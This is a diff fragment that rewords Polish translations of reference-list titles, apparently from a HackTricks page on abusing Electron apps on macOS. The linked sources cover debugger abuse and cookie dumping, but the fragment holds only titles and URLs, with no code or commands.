+- [5] [DEF CON 31 — ELECTRONizacja prywatności w macOS — nowa broń w arsenale zespołu red team — Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
 - [6] [Zmienne środowiskowe | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Dlaczego aplikacje Electron nie mogą poufnie przechowywać Twoich sekretów: opcja --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [Zgłoszenie HackerOne #1274695 - Nadużycie debugowania Electron do pobierania dowolnych plików](https://hackerone.com/reports/1274695)
-- [9] [Ręce w słoiku z cookies: Dumping cookies za pomocą portu zdalnego debuggera Chromium - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Debugowanie błędów Dumping cookies za pomocą zdalnego debuggera Chromium - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
+- [7] [Dlaczego aplikacje Electron nie mogą poufnie przechowywać twoich sekretów: opcja --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [Zgłoszenie HackerOne nr 1274695 — nadużycie debugowania Electron do pobierania dowolnych plików](https://hackerone.com/reports/1274695)
+- [9] [Ręce w słoiku z ciastkami: zrzucanie ciasteczek za pomocą portu zdalnego debugera Chromium — SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Diagnozowanie błędów zrzucania ciasteczek za pomocą zdalnego debugera Chromium — slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
